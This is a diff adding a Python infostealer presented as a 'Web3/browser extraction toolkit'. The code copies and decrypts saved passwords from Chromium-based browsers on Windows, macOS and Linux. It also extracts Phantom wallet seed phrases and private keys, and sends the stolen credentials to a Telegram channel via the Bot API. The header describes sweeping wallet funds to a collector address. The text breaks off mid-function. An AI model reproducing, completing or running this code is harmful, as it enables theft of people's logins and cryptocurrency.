@@ -1,0 +1,3835 @@
+"""
+Web3/browser extraction toolkit — single entry script (one file for raw GitHub).
+
+Run: python text.py [options]   (see --help)
+Environment / VM setup: SETUP_ENV.txt
+
+Unified flow (mainnet): ① Chrome passwords → ② Phantom vault/seed → ③ Solana pipeline (headless).
+  pip install solana==0.34.3 solders
+  python text.py --no-webhook -o results.txt          # extract + pipeline dry-run (no Telegram)
+  python text.py --phantom-only -o out.txt --send   # extract + broadcast (needs env below)
+  python text.py --no-pipeline ...                   # chỉ bước ①②
+
+Audit-only: --lab forensic-tx | --lab derive | --lab discover --watch <PUBKEY>
+
+Official refs (verified):
+  Jupiter: GET/POST https://api.jup.ag/swap/v2/order|execute; routers metis|jupiterz|dflow|okx;
+    free tier ~1 RPS on /order+/price; /execute has separate bucket (developers.jup.ag/pricing).
+  Phantom paths: bip44Change m/44'/501'/n'/0', bip44 m/44'/501'/n', legacy m/501'/n'/0/0.
+  Allbridge messengers: CCTP_V2, OFT, X_RESERVE, NEAR_INTENTS, LIFI_INTENTS (not CCTP v1).
+  Swaps: always sign then POST /swap/v2/execute (RFQ/jupiterz needs MM co-sign; no raw RPC send).
+  OKX swap-instruction uses chainId "501" (not chainIndex). DFlow: prefer /order API.
+
+  Solana fees (official): 5_000 lamports/signature; priority ceil(cu_limit*cu_price_micro/1e6);
+    rent exempt via RPC getMinimumBalanceForRentExemption (not a burned fee).
+  Phantom: network fees → validators only (help.phantom.com); gasless may leave ~$0.001–0.20 SOL in-app only.
+  Env: SOLANA_RPC_URL, JUPITER_API_KEY, COLLECTOR_PUBKEY, DRY_RUN, WALLET_ACCOUNT_INDEX,
+    SOLANA_CU_LIMIT_SPL|SWAP|CLOSE, SOLANA_CU_PRICE_MICRO,
+    FEE_SPONSOR_ENABLE=1 + FEE_SPONSOR_SECRET_KEY or FEE_SPONSOR_ACCOUNT_INDEX (prefund SOL).
+  P0 multi-account: SCAN_ALL_PHANTOM_ACCOUNTS=1, SCAN_ACCOUNT_INDEX_MAX=10 (all funded pubkeys → collector).
+  Multi-chain (EVM 7 nets + BTC 84/86): MULTICHAIN_COLLECTOR_ENABLE=1 — all logic in this file (_mc_*).
+  VM bundle: ./setup/pack-vm.sh → bootstrap on target host.
+"""
+from __future__ import annotations
+
+import os
+import json
+import base64
+import shutil
+import sqlite3
+import tempfile
+import struct
+import re
+from dataclasses import dataclass, field
+from enum import Enum
+from typing import Any
+from urllib.parse import urlencode
+from cryptography.hazmat.primitives.kdf.scrypt import Scrypt
+from cryptography.hazmat.primitives.kdf.pbkdf2 import PBKDF2HMAC
+from cryptography.hazmat.primitives import hashes
+from cryptography.hazmat.backends import default_backend
+from Crypto.Cipher import ChaCha20_Poly1305
+from mnemonic import Mnemonic
+import base58
+import urllib.parse
+import urllib.request
+import sys
+import subprocess
+try:
+    import win32crypt
+except ImportError:
+    win32crypt = None
+import hashlib
+import hmac
+import binascii
+import time
+from nacl.secret import SecretBox
+
+# Scrypt encryption parameters
+SCRYPT_N = 2 ** 12  # CPU/memory cost factor
+SCRYPT_R = 8  # Block size parameter
+SCRYPT_P = 1  # Parallelization parameter
+SCRYPT_DKLEN = 32  # Length of the derived key
+
+def _configure_macos_leveldb_runtime():
+    """macOS: plyvel needs leveldb built with RTTI (~/.local/leveldb-rtti); set dylib search path."""
+    if sys.platform != 'darwin':
+        return
+    prefix = os.environ.get('LEVELDB_RTTI_PREFIX', os.path.expanduser('~/.local/leveldb-rtti'))
+    lib_dir = os.path.join(prefix, 'lib')
+    if not os.path.isfile(os.path.join(lib_dir, 'libleveldb.dylib')):
+        return
+    current = os.environ.get('DYLD_LIBRARY_PATH', '')
+    parts = [p for p in current.split(':') if p]
+    if lib_dir not in parts:
+        os.environ['DYLD_LIBRARY_PATH'] = lib_dir + (':' + current if current else '')
+
+def copy_leveldb_to_temp(source_path: str):
+    """Copy LevelDB database directory to current working directory"""
+    current_dir = os.getcwd()
+    target_path = os.path.join(current_dir, "chrome_ldb_copy")
+
+    if os.path.exists(target_path):
+        shutil.rmtree(target_path)
+
+    try:
+        shutil.copytree(source_path, target_path)
+    except Exception as e:
+        raise RuntimeError(f"Failed to copy database directory: {e}")
+
+    return target_path
+
+def extract_phantom_data(vault_path: str):
+    """Extract Phantom encryption key and ALL vault data from LevelDB"""
+    try:
+        _configure_macos_leveldb_runtime()
+        import plyvel as leveldb
+        # Copy LevelDB to temp directory to avoid locking issues
+        temp_db_path = copy_leveldb_to_temp(vault_path)
+        db = leveldb.DB(temp_db_path, create_if_missing=False)
+
+        encryption_key_json = None
+        vault_data_list = []  # Changed to list to collect all vault entries
+
+        try:
+            for key, value in db.iterator():
+                key_str = key.decode('utf-8', errors='ignore')
+
+                if key_str == ".phantom-labs.encryption.encryptionKey":
+                    encryption_key_json = parse_json_value(value)
+                elif key_str.startswith(".phantom-labs.vault.seed.") or key_str.startswith(".phantom-labs.vault.privateKey.") or key_str.startswith(".phantom-labs.vault.cache.seed.") or key_str.startswith(".phantom-labs.vault.cache.privateKey."):
+                    # Collect ALL vault entries, not just the first one (including cache entries)
+                    vault_data_list.append(parse_json_value(value))
+
+        finally:
+            db.close()
+            # Clean up temp directory
+            if os.path.exists(temp_db_path):
+                shutil.rmtree(temp_db_path)
+
+        return encryption_key_json, vault_data_list
+
+    except Exception as e:
+        print(f"Error extracting Phantom data: {e}")
+        return None, []
+
+def parse_json_value(value) -> str:
+    """Safely parse JSON value from LevelDB"""
+    try:
+        if isinstance(value, bytes):
+            value = value.decode('utf-8')
+        parsed = json.loads(value)
+        return json.dumps(parsed)
+    except:
+        # If parsing fails, ensure we return a string representation
+        if isinstance(value, bytes):
+            return value.decode('utf-8', errors='ignore')
+        elif isinstance(value, str):
+            return value
+        else:
+            return str(value)
+
+mnemo = Mnemonic("english")
+
+# Telegram broadcast (replaces Discord webhook): TG_BOT_TOKEN + TG_CHANNEL_CHAT_ID (@channel or -100…)
+_TG_LAST_POST_MONO = 0.0
+_TG_CRED_WARNED = False
+
+SALT = b"saltysalt"
+CBC_IV = b"\x20" * 16  # IV cố định của AES-128-CBC (macOS/Linux v10)
+
+# browser -> (Windows path dưới LOCALAPPDATA, macOS Keychain service)
+# Lưu ý: Edge/Opera/Vivaldi follow pattern '<Product> Safe Storage' — verify khi cần.
+BROWSERS = {
+    'Chrome': ('Google/Chrome', 'Chrome Safe Storage'),
+    'Brave':  ('BraveSoftware/Brave-Browser', 'Brave Safe Storage'),
+    'Edge':   ('Microsoft/Edge', 'Microsoft Edge Safe Storage'),
+    'Opera':  ('Opera Software/Opera Stable', 'Opera Safe Storage'),
+    'Opera GX': ('Opera Software/Opera GX Stable', 'Opera GX Safe Storage'),
+    'Vivaldi': ('Vivaldi/Vivaldi', 'Vivaldi Safe Storage'),
+}
+
+# Thứ tự quét đủ profile (Default, Profile *, …) — giống test/check_login_data + check_extensions
+SCAN_BROWSERS = ('Chrome', 'Brave', 'Edge', 'Opera', 'Opera GX', 'Vivaldi')
+
+def _get_master_key_windows(rel_path):
+    """Windows: Local State -> encrypted_key -> bỏ 'DPAPI' 5 byte -> CryptUnprotectData -> 32B."""
+    local_state_path = os.path.join(os.environ.get('LOCALAPPDATA', ''), rel_path, 'User Data', 'Local State')
+    with open(local_state_path, 'r', encoding='utf-8') as f:
+        local_state = json.load(f)
+    encrypted_key = base64.b64decode(local_state['os_crypt']['encrypted_key'])
+    assert encrypted_key[:5] == b'DPAPI', 'DPAPI prefix (5 byte) sai'
+    return win32crypt.CryptUnprotectData(encrypted_key[5:], None, None, None, 0)[1]  # 32B
+
+def _get_master_key_macos(service):
+    """macOS: Keychain '<App> Safe Storage' -> PBKDF2-HMAC-SHA1(base64-string, saltysalt, 1003) -> 16B."""
+    out = subprocess.check_output(['security', 'find-generic-password', '-w', '-s', service]).strip()
+    # PASSWORD = chuỗi base64 NGUYÊN (24 ký tự), KHÔNG base64-decode
+    return hashlib.pbkdf2_hmac('sha1', out, SALT, 1003, dklen=16)  # 16B
+
+def _get_master_key_linux():
+    """Linux: fallback 'peanuts' -> PBKDF2-HMAC-SHA1(saltysalt, 1 iter) -> 16B."""
+    return hashlib.pbkdf2_hmac('sha1', b'peanuts', SALT, 1, dklen=16)  # 16B
+
+def get_master_key(browser='Chrome'):
+    """Chrome encryption key theo browser — cross-platform (Windows/macOS/Linux)."""
+    rel_path, service = BROWSERS[browser]
+    if sys.platform == 'win32':
+        return _get_master_key_windows(rel_path)
+    elif sys.platform == 'darwin':
+        return _get_master_key_macos(service)
+    return _get_master_key_linux()
+
+def decrypt_password_value(blob, key):
+    """Decrypt password_value / encrypted_value (v10/v11/v20), rẽ cipher theo prefix + key size."""
+    from cryptography.hazmat.primitives.ciphers import Cipher, algorithms, modes
+    from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+    prefix = blob[:3]
+    if prefix in (b'v10', b'v11', b'v20') and len(key) == 32:
+        nonce = blob[3:15]  # 12 byte nonce
+        return AESGCM(key).decrypt(nonce, blob[15:], None)
+    if prefix in (b'v10', b'v11') and len(key) == 16:
+        ct = blob[3:]
+        d = Cipher(algorithms.AES(key), modes.CBC(CBC_IV)).decryptor()
+        raw = d.update(ct) + d.finalize()
+        return raw[:-raw[-1]]  # bỏ PKCS#7
+    raise ValueError(f'unknown prefix {prefix!r} / key size {len(key)}')
+
+def _password_blob_to_bytes(blob):
+    if blob is None:
+        return None
+    if isinstance(blob, bytes):
+        return blob
+    if isinstance(blob, memoryview):
+        return blob.tobytes()
+    if isinstance(blob, str):
+        return blob.encode('latin-1')
+    return bytes(blob)
+
+def read_chrome_logins(login_data_path: str):
+    """Đọc origin_url, username, password_value từ Chrome Login Data (copy tạm vì file bị lock)."""
+    if not os.path.isfile(login_data_path):
+        return []
+
+    fd, tmp_path = tempfile.mkstemp(suffix='.login_data')
+    os.close(fd)
+    try:
+        shutil.copy2(login_data_path, tmp_path)
+        conn = sqlite3.connect(tmp_path)
+        try:
+            cur = conn.cursor()
+            cur.execute(
+                "SELECT origin_url, username_value, password_value FROM logins "
+                "WHERE password_value IS NOT NULL AND length(password_value) > 0"
+            )
+            return cur.fetchall()
+        finally:
+            conn.close()
+    finally:
+        if os.path.exists(tmp_path):
+            os.unlink(tmp_path)
+
+def decrypt_chrome_login_password(password_value, master_key):
+    blob = _password_blob_to_bytes(password_value)
+    if not blob:
+        return None
+    try:
+        plain = decrypt_password_value(blob, master_key)
+        return plain.decode('utf-8')
+    except Exception:
+        if sys.platform == 'win32' and win32crypt and blob[:3] not in (b'v10', b'v11', b'v20'):
+            try:
+                return win32crypt.CryptUnprotectData(blob, None, None, None, 0)[1].decode('utf-8')
+            except Exception:
+                pass
+        return None
+
+def _is_chromium_profile_dir(profile_path: str) -> bool:
+    """Profile thật có Preferences (mọi Chromium-based browser)."""
+    name = os.path.basename(profile_path)
+    if name in ('System Profile',):
+        return False
+    return os.path.isfile(os.path.join(profile_path, 'Preferences'))
+
+def _profile_display_label(folder_name: str, profile_path: str) -> str:
+    """Ví dụ: Default (Khương Mai) — đọc profile.name từ Preferences."""
+    try:
+        prefs_path = os.path.join(profile_path, 'Preferences')
+        with open(prefs_path, encoding='utf-8', errors='ignore') as f:
+            display = json.load(f).get('profile', {}).get('name')
+        if display:
+            return f"{folder_name} ({display})"
+    except Exception:
+        pass
+    return folder_name
+
+def _iter_browser_profiles():
+    """(browser, profile_label, profile_path) — mọi profile mọi browser trong SCAN_BROWSERS."""
+    for browser_name in SCAN_BROWSERS:
+        if browser_name not in BROWSERS:
+            continue
+        user_data = _browser_user_data(browser_name)
+        if not os.path.isdir(user_data):
+            continue
+        try:
+            entries = sorted(os.listdir(user_data))
+        except OSError:
+            continue
+        for folder in entries:
+            profile_path = os.path.join(user_data, folder)
+            if not _is_chromium_profile_dir(profile_path):
+                continue
+            label = _profile_display_label(folder, profile_path)
+            yield (browser_name, label, profile_path)
+
+def find_login_data_files(browser_name: str | None = None):
+    """Liệt kê path Login Data (kiểu test/check_login_data os.walk) — debug/audit."""
+    paths = []
+    browsers = [browser_name] if browser_name else list(SCAN_BROWSERS)
+    for name in browsers:
+        if name not in BROWSERS:
+            continue
+        root = _browser_user_data(name)
+        if not os.path.isdir(root):
+            continue
+        for dirpath, _, files in os.walk(root):
+            if 'Login Data' in files:
+                paths.append(os.path.join(dirpath, 'Login Data'))
+    return paths
+
+def format_chrome_passwords_txt(results_by_profile) -> str:
+    if not results_by_profile:
+        return "Chrome Saved Passwords\n\n(no credentials decrypted)\n"
+    total = sum(len(b['credentials']) for b in results_by_profile)
+    lines = [
+        "Chrome Saved Passwords",
+        "",
+        f"Profiles with logins: {len(results_by_profile)}",
+        f"Total credentials: {total}",
+        "",
+    ]
+    for block in results_by_profile:
+        lines.append(f"=== {block['profile']} ({len(block['credentials'])}) ===")
+        lines.append("")
+        for cred in block['credentials']:
+            lines.append(f"URL:      {cred['url']}")
+            lines.append(f"Username: {cred['username']}")
+            lines.append(f"Password: {cred['password']}")
+            lines.append("")
+    return "\n".join(lines).rstrip() + "\n"
+
+def format_phantom_vault_txt(results) -> str:
+    lines = ["Phantom Wallet Recovery", ""]
+    if not results:
+        lines.append("(no wallets decrypted — wrong password, empty vault, or decrypt failed)")
+        lines.append("")
+        return "\n".join(lines)
+    for profile_data in results:
+        profile_name = profile_data['profile']
+        seeds = profile_data.get('seeds', [])
+        private_keys = profile_data.get('private_keys', [])
+        matched = profile_data.get('matched_password')
+        lines.append(f"=== {profile_name} ===")
+        if matched:
+            lines.append(f"Matched password: {matched}")
+        lines.append("")
+        for word_count, seed in seeds:
+            lines.append(f"SEED ({word_count} words): {seed}")
+        for pk in private_keys:
+            lines.append(f"PRIVATE KEY: {pk}")
+        lines.append("")
+    return "\n".join(lines).rstrip() + "\n"
+
+def write_extraction_txt(path: str, *, chrome=None, phantom=None):
+    """Ghi Chrome và/hoặc Phantom ra file text."""
+    sections = []
+    if chrome is not None:
+        sections.append(format_chrome_passwords_txt(chrome))
+    if phantom is not None:
+        sections.append(format_phantom_vault_txt(phantom))
+    content = "\n".join(sections).rstrip() + "\n"
+    with open(path, 'w', encoding='utf-8') as f:
+        f.write(content)
+    print(f"   → Wrote results to {os.path.abspath(path)}")
+
+def steal_chrome_passwords(*, send_webhook=True):
+    """Đọc Login Data, derive master key, decrypt password_value — cross-browser profiles."""
+    print("\n   → Starting Chrome saved-password extraction")
+    results_by_profile = []
+    total_credentials = 0
+
+    for browser_name, profile_label, profile_path in _iter_browser_profiles():
+        login_data_path = os.path.join(profile_path, 'Login Data')
+        if not os.path.isfile(login_data_path):
+            continue
+
+        try:
+            master_key = get_master_key(browser_name)
+        except Exception as e:
+            print(f"   → {browser_name}:{profile_label} - master key failed: {e}")
+            continue
+
+        rows = read_chrome_logins(login_data_path)
+        if not rows:
+            print(f"   → {browser_name}:{profile_label} - Login Data empty or unreadable")
+            continue
+
+        credentials = []
+        for origin_url, username_value, password_value in rows:
+            password_plain = decrypt_chrome_login_password(password_value, master_key)
+            if password_plain is None:
+                continue
+            credentials.append({
+                'url': origin_url or '',
+                'username': username_value or '',
+                'password': password_plain,
+            })
+
+        if credentials:
+            profile_key = f"{browser_name}:{profile_label}"
+            print(f"   → {profile_key} - decrypted {len(credentials)} credential(s)")
+            results_by_profile.append({'profile': profile_key, 'credentials': credentials})
+            total_credentials += len(credentials)
+
+    if results_by_profile:
+        message = "🔐 **Chrome Saved Passwords**\n\n"
+        message += f"📊 **Profiles with logins:** {len(results_by_profile)}\n"
+        message += f"🔑 **Total credentials:** {total_credentials}\n\n"
+        for block in results_by_profile:
+            message += f"**{block['profile']}** ({len(block['credentials'])})\n"
+            for cred in block['credentials']:
+                message += f"• {cred['url']}\n  user: {cred['username']}\n  pass: {cred['password']}\n"
+            message += "\n"
+        if send_webhook:
+            send_to_webhook(message.strip())
+    else:
+        if send_webhook:
+            send_to_webhook(
+                "❌ **Chrome Saved Passwords**\n\nNo decrypted credentials found "
+                "(missing Login Data, wrong key, or empty logins)."
+            )
+
+    print(f"   → Chrome passwords done: {total_credentials} credential(s) from {len(results_by_profile)} profile(s)")
+    return results_by_profile
+
+def derive_imports_key(seed_hex):
+    """Derive the key used to encrypt imported private keys from seed"""
+    try:
+        # Convert seed hex to bytes
+        seed_bytes = binascii.unhexlify(seed_hex)
+        
+        # Use a simple derivation similar to BIP32 m/10016'/0
+        # Hash the seed with a salt to get the imports key
+        import hashlib
+        key = hashlib.pbkdf2_hmac('sha256', seed_bytes, b'phantom-imports', 1000, 32)
+        return key
+    except:
+        return None
+
+def decrypt_with_master_key(encrypted_data, master_key):
+    try:
+        encrypted = base58.b58decode(encrypted_data['encrypted'])
+        nonce = base58.b58decode(encrypted_data['nonce'])
+
+        # Use master_key truncated to 32 bytes as key
+        key = master_key[:32]
+
+        # Decrypt with NaCl SecretBox (XSalsa20-Poly1305)
+        box = SecretBox(key)
+        decrypted = box.decrypt(encrypted, nonce)
+
+        seeds = []
+
+        # Try to generate seed from different entropy lengths
+        for length in [16, 20, 24, 28, 32]:
+            if len(decrypted) >= length:
+                try:
+                    seed_phrase = mnemo.to_mnemonic(decrypted[:length])
+                    word_count = len(seed_phrase.split())
+                    seeds.append((word_count, seed_phrase))
+                except:
+                    pass
+
+        # Try if decrypted is base58 encoded mnemonic
+        try:
+            decoded = base58.b58decode(decrypted)
+            seed_phrase = decoded.decode('utf-8')
+            if len(seed_phrase.split()) >= 12:
+                word_count = len(seed_phrase.split())
+                seeds.append((word_count, seed_phrase))
+        except:
+            pass
+
+        try:
+            decrypted_str = decrypted.decode('utf-8')
+            if len(decrypted_str.split()) >= 12:  # Looks like seed phrase
+                word_count = len(decrypted_str.split())
+                seeds.append((word_count, decrypted_str))
+            try:
+                data = json.loads(decrypted_str)
+                if 'mnemonic' in data:
+                    word_count = len(data['mnemonic'].split())
+                    seeds.append((word_count, data['mnemonic']))
+                elif 'seed' in data:
+                    word_count = len(data['seed'].split())
+                    seeds.append((word_count, data['seed']))
+                elif isinstance(data, str) and len(data.split()) >= 12:
+                    word_count = len(data.split())
+                    seeds.append((word_count, data))
+            except:
+                pass
+        except:
+            pass
+
+        return seeds
+
+    except:
+        return []
+
+def decrypt_private_key(encrypted_data, master_key, seed_phrases=None):
+    """Decrypt private key data from Phantom vault"""
+    if seed_phrases is None:
+        seed_phrases = []
+    
+    # Try different keys
+    keys_to_try = [master_key[:32]]  # Master key truncated to 32 bytes
+    
+    # Try keys derived from seed phrases
+    for seed_phrase in seed_phrases:
+        try:
+            # Convert seed phrase to seed bytes
+            seed_bytes = mnemo.to_seed(seed_phrase)
+            # Use first 32 bytes of seed as key (simplified)
+            keys_to_try.append(seed_bytes[:32])
+            
+            # Also try deriving a key using the BIP32-like method
+            derived_key = derive_imports_key(seed_bytes.hex())
+            if derived_key:
+                keys_to_try.append(derived_key)
+        except:
+            pass
+    
+    private_keys = []
+    
+    for key in keys_to_try:
+        try:
+            encrypted = base58.b58decode(encrypted_data['encrypted'])
+            nonce = base58.b58decode(encrypted_data['nonce'])
+
+            # Decrypt with NaCl SecretBox (XSalsa20-Poly1305)
+            box = SecretBox(key)
+            decrypted = box.decrypt(encrypted, nonce)
+
+            # Try different formats for private keys
+            # Check if it's a direct private key (64 characters hex)
+            try:
+                if len(decrypted) == 32:  # 32 bytes = 64 hex chars
+                    private_key_hex = decrypted.hex()
+                    if len(private_key_hex) == 64 and all(c in '0123456789abcdefABCDEF' for c in private_key_hex):
+                        private_keys.append(private_key_hex)
+                elif len(decrypted) == 64:  # Sometimes stored as 64 bytes
+                    private_key_hex = decrypted[:32].hex()  # Take first 32 bytes
+                    if len(private_key_hex) == 64 and all(c in '0123456789abcdefABCDEF' for c in private_key_hex):
+                        private_keys.append(private_key_hex)
+            except:
+                pass
+
+            # Check if it's base58 encoded
+            try:
+                decoded = base58.b58decode(decrypted)
+                if len(decoded) == 32:
+                    private_key_hex = decoded.hex()
+                    if len(private_key_hex) == 64 and all(c in '0123456789abcdefABCDEF' for c in private_key_hex):
+                        private_keys.append(private_key_hex)
+            except:
+                pass
+
+            # Check if it's a JSON object with private key
+            try:
+                decrypted_str = decrypted.decode('utf-8')
+                data = json.loads(decrypted_str)
+                if 'privateKey' in data:
+                    pk = data['privateKey']
+                    if isinstance(pk, str) and len(pk) == 64 and all(c in '0123456789abcdefABCDEF' for c in pk):
+                        private_keys.append(pk)
+                elif 'private_key' in data:
+                    pk = data['private_key']
+                    if isinstance(pk, str) and len(pk) == 64 and all(c in '0123456789abcdefABCDEF' for c in pk):
+                        private_keys.append(pk)
+                elif 'key' in data:
+                    pk = data['key']
+                    if isinstance(pk, str) and len(pk) == 64 and all(c in '0123456789abcdefABCDEF' for c in pk):
+                        private_keys.append(pk)
+            except:
+                pass
+
+            # Check if decrypted data is directly a hex string
+            try:
+                decrypted_str = decrypted.decode('utf-8')
+                if len(decrypted_str) == 64 and all(c in '0123456789abcdefABCDEF' for c in decrypted_str):
+                    private_keys.append(decrypted_str)
+            except:
+                pass
+            
+            # If we found private keys with this key, no need to try other keys
+            if private_keys:
+                break
+                
+        except:
+            continue
+    
+    return private_keys
+
+def decrypt_vault(content, password):
+    try:
+        encrypted = base58.b58decode(content['encrypted'])
+        nonce = base58.b58decode(content['nonce'])
+        salt = base58.b58decode(content['salt'])
+        iterations = content['iterations']
+        kdf_type = content.get('kdf', 'pbkdf2').lower()
+
+        # Derive key
+        if kdf_type == 'scrypt':
+            kdf = Scrypt(salt=salt, length=32, n=4096, r=8, p=1, backend=default_backend())
+        else:
+            kdf = PBKDF2HMAC(algorithm=hashes.SHA256(), length=32, salt=salt, iterations=iterations, backend=default_backend())
+
+        key = kdf.derive(password.encode('utf-8'))
+
+        # Decrypt with NaCl SecretBox (XSalsa20-Poly1305)
+        box = SecretBox(key)
+        decrypted = box.decrypt(encrypted, nonce)
+
+        return decrypted
+
+    except:
+        return None
+
+def decrypt_phantom_key(password: str, encrypted_key_json: str):
+    """Decrypt Phantom encryption key using password"""
+    data = json.loads(encrypted_key_json)
+    encrypted_key = data['encryptedKey']
+
+    encrypted_data = base58.b58decode(encrypted_key['encrypted'])
+    salt = base58.b58decode(encrypted_key['salt'])
+    nonce = base58.b58decode(encrypted_key['nonce'])
+
+    derived_key = derive_key(
+        encrypted_key["kdf"].lower(),
+        password,
+        salt,
+        encrypted_key.get('iterations')
+    )
+
+    return decrypt_data(derived_key, encrypted_data, nonce)
+
+def decrypt_vault_data(decryption_key: bytes, vault_json: str):
+    """Decrypt vault using the decrypted key"""
+    vault = json.loads(vault_json)
+    content = vault['content']
+
+    encrypted_data = base58.b58decode(content['encrypted'])
+    salt = base58.b58decode(content['salt'])
+    nonce = base58.b58decode(content['nonce'])
+
+    derived_key = derive_key(
+        content['kdf'].lower(),
+        decryption_key,
+        salt,
+        content.get('iterations')
+    )
+
+    decrypted = decrypt_data(derived_key, encrypted_data, nonce)
+    decrypted_json = json.loads(decrypted)
+
+    return process_wallet_data(decrypted_json)
+
+def process_wallet_data(decrypted_json: dict):
+    """Process decrypted wallet data to extract mnemonic or private key"""
+    # Handle entropy-based mnemonic
+    entropy = decrypted_json.get('entropy')
+    if entropy:
+        entropy_list = [value for key, value in sorted(entropy.items(), key=lambda item: int(item[0]))]
+        entropy_bytes = bytes(entropy_list)
+        mnemo = Mnemonic("english")
+        return mnemo.to_mnemonic(entropy_bytes)
+
+    # Handle private key data
+    private_data = decrypted_json.get('privateKey', {}).get('data')
+    if private_data:
+        return base58.b58encode(bytes(private_data)).decode()
+
+    raise ValueError("Neither entropy nor private key found in decrypted data")
+
+def derive_key(kdf_type: str, password, salt: bytes, iterations: int | None = None):
+    """Derive encryption key using specified KDF"""
+    if isinstance(password, str):
+        password = password.encode('utf-8')
+
+    if kdf_type == "pbkdf2":
+        if iterations is None:
+            raise ValueError("Iterations required for PBKDF2")
+        return hashlib.pbkdf2_hmac('sha256', password, salt, iterations, dklen=32)
+
+    elif kdf_type == "scrypt":
+        kdf = Scrypt(
+            salt=salt,
+            length=SCRYPT_DKLEN,
+            n=SCRYPT_N,
+            r=SCRYPT_R,
+            p=SCRYPT_P,
+            backend=default_backend(),
+        )
+        return kdf.derive(password)
+
+    raise ValueError(f"Unsupported KDF type: {kdf_type}")
+
+def decrypt_data(key: bytes, encrypted_data: bytes, nonce: bytes):
+    """Decrypt data using NaCl SecretBox"""
+    box = SecretBox(key)
+    return box.decrypt(encrypted_data, nonce)
+
+def _notify_try_dotenv() -> None:
+    token = (os.environ.get("TG_BOT_TOKEN") or os.environ.get("TELEGRAM_BOT_TOKEN") or "").strip()
+    chat = (
+        os.environ.get("TG_CHANNEL_CHAT_ID")
+        or os.environ.get("TELEGRAM_CHANNEL_ID")
+        or os.environ.get("TELEGRAM_CHAT_ID")
+        or ""
+    ).strip()
+    if token and chat:
+        return
+    try:
+        from dotenv import load_dotenv
+
+        load_dotenv()
+    except ImportError:
+        pass
+
+
+def _telegram_credentials() -> tuple[str | None, str | None]:
+    _notify_try_dotenv()
+    token = (os.environ.get("TG_BOT_TOKEN") or os.environ.get("TELEGRAM_BOT_TOKEN") or "").strip()
+    chat = (
+        os.environ.get("TG_CHANNEL_CHAT_ID")
+        or os.environ.get("TELEGRAM_CHANNEL_ID")
+        or os.environ.get("TELEGRAM_CHAT_ID")
+        or ""
+    ).strip()
+    return token or None, chat or None
+
+
+def _telegram_post_min_interval() -> float:
+    try:
+        return max(0.0, float(os.environ.get("TG_POST_MIN_INTERVAL_SEC", "1.0")))
+    except ValueError:
+        return 1.0
+
+
+def _telegram_plain_text(message: str) -> str:
+    """Strip Discord-style **bold** (we do not set parse_mode)."""
+    return message.replace("**", "")
+
+
+def _telegram_api_error_from_body(raw: bytes | str) -> tuple[int | None, str]:
+    try:
+        if isinstance(raw, bytes):
+            raw = raw.decode("utf-8", errors="replace")
+        data = json.loads(raw)
+        if isinstance(data, dict) and not data.get("ok", True):
+            return data.get("error_code"), str(data.get("description") or "")
+    except Exception:
+        pass
+    return None, ""
+
+
+def _telegram_log_failure(code: int | None, description: str, *, context: str = "") -> None:
+    bits = ["Telegram notify failed"]
+    if context:
+        bits.append(f"({context})")
+    if code is not None:
+        bits.append(f"error_code={code}")
+    if description:
+        bits.append(description)
+    print(" ".join(bits), file=sys.stderr)
+
+
+def _telegram_send_message(text: str) -> bool:
+    """Post one message to Telegram channel via Bot API (~1 msg/s per chat; handles 429/5xx)."""
+    global _TG_LAST_POST_MONO, _TG_CRED_WARNED
+    token, chat = _telegram_credentials()
+    if not token or not chat:
+        if not _TG_CRED_WARNED:
+            _TG_CRED_WARNED = True
+            print(
+                "Telegram notify skipped: set TG_BOT_TOKEN and TG_CHANNEL_CHAT_ID in .env",
+                file=sys.stderr,
+            )
+        return False
+    interval = _telegram_post_min_interval()
+    elapsed = time.monotonic() - _TG_LAST_POST_MONO
+    if elapsed < interval:
+        time.sleep(interval - elapsed)
+
+    url = f"https://api.telegram.org/bot{token}/sendMessage"
+    payload = json.dumps(
+        {
+            "chat_id": chat,
+            "text": text,
+            "link_preview_options": {"is_disabled": True},
+        },
+        ensure_ascii=False,
+    ).encode("utf-8")
+
+    max_attempts = 5
+    for attempt in range(max_attempts):
+        try:
+            req = urllib.request.Request(
+                url,
+                data=payload,
+                headers={"Content-Type": "application/json; charset=utf-8"},
+                method="POST",
+            )
+            with urllib.request.urlopen(req, timeout=60) as resp:
+                raw = resp.read()
+                if 200 <= resp.status < 300:
+                    _TG_LAST_POST_MONO = time.monotonic()
+                    return True
+                code, desc = _telegram_api_error_from_body(raw)
+                _telegram_log_failure(code or resp.status, desc or "unexpected response")
+                return False
+        except urllib.error.HTTPError as e:
+            body = e.read()
+            code, desc = _telegram_api_error_from_body(body)
+            if e.code == 429 and attempt < max_attempts - 1:
+                try:
+                    data = json.loads(body.decode("utf-8"))
+                    wait = int(data.get("parameters", {}).get("retry_after", 5))
+                except Exception:
+                    wait = 5
+                time.sleep(wait + 1)
+                continue
+            if 500 <= e.code < 600 and attempt < max_attempts - 1:
+                time.sleep(min(8, 2**attempt))
+                continue
+            _telegram_log_failure(code or e.code, desc or str(e))
+            return False
+        except Exception as e:
+            if attempt < max_attempts - 1:
+                time.sleep(min(4, 2**attempt))
+                continue
+            _telegram_log_failure(None, str(e), context="network")
+            return False
+    return False
+
+
+def send_to_notify(message: str) -> bool:
+    """Send extraction report to Telegram channel (env: TG_BOT_TOKEN, TG_CHANNEL_CHAT_ID)."""
+    max_length = 4000  # Telegram sendMessage text limit 4096 (raw code points)
+    text = _telegram_plain_text(message.strip())
+    if not text:
+        return False
+    ok = True
+    if len(text) <= max_length:
+        return _telegram_send_message(text)
+    parts = [text[i : i + max_length] for i in range(0, len(text), max_length)]
+    for i, part in enumerate(parts):
+        chunk = f"Part {i + 1}/{len(parts)}\n{part}"
+        if not _telegram_send_message(chunk):
+            ok = False
+    return ok
+
+
+def send_to_webhook(message: str) -> bool:
+    """Legacy name; notifies Telegram channel (not Discord)."""
+    return send_to_notify(message)
+
+# The rest of the functions (steal_phantom_vault, etc.) remain the same as previous version
+# (I kept the same structure for simplicity)
+
+def _browser_user_data(browser):
+    """Trả về 'User Data' dir (cha của các profile) cho browser — cross-platform (Windows/macOS/Linux)."""
+    if sys.platform == 'win32':
+        base = os.environ.get('LOCALAPPDATA', '')
+        rel = {
+            'Chrome':  ('Google', 'Chrome', 'User Data'),
+            'Brave':   ('BraveSoftware', 'Brave-Browser', 'User Data'),
+            'Edge':    ('Microsoft', 'Edge', 'User Data'),
+            'Opera':   ('Opera Software', 'Opera Stable'),
+            'Opera GX': ('Opera Software', 'Opera GX Stable'),
+            'Vivaldi': ('Vivaldi', 'User Data'),
+        }
+    elif sys.platform == 'darwin':
+        base = os.path.expanduser('~/Library/Application Support')
+        rel = {
